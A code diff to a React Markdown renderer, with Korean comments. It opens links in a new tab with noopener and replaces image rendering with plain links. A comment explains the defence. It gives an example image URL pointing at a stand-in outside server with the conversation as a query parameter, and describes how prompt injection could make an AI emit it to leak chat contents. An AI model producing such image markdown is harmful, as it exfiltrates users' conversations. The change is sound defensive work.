@@ -8,14 +8,27 @@ interface MarkdownProps {
   className?: string
 }
 
-// 링크는 새 탭으로 열어 공부하던 화면을 벗어나지 않게 함
-// (noopener: 열린 페이지가 이 화면을 조작하지 못하게 막음)
+const linkProps = { target: '_blank', rel: 'noopener noreferrer' } as const
+
 const components: Components = {
+  // 링크는 새 탭으로 열어 공부하던 화면을 벗어나지 않게 함
+  // (noopener: 열린 페이지가 이 화면을 조작하지 못하게 막음)
   a: ({ href, children }) => (
-    <a href={href} target="_blank" rel="noopener noreferrer">
+    <a href={href} {...linkProps}>
       {children}
     </a>
   ),
+  // 이미지는 불러오지 않고 링크로만 보여 줌 (눌러야 열림)
+  // 이미지는 화면에 그리는 순간 브라우저가 그 주소로 요청을 보냄
+  // AI가 프롬프트 인젝션으로 ![](https://외부서버/?data=대화내용) 같은 이미지를 쓰게 되면, 보기만 해도 대화 내용이 외부로 새어 나감
+  img: ({ src, alt }) =>
+    typeof src === 'string' && src ? (
+      <a href={src} {...linkProps}>
+        이미지: {alt || src}
+      </a>
+    ) : (
+      <span>{alt}</span>
+    ),
 }
 
 // 마크다운을 화면 요소(제목·목록·코드 블록·표 등)로 그려 줌
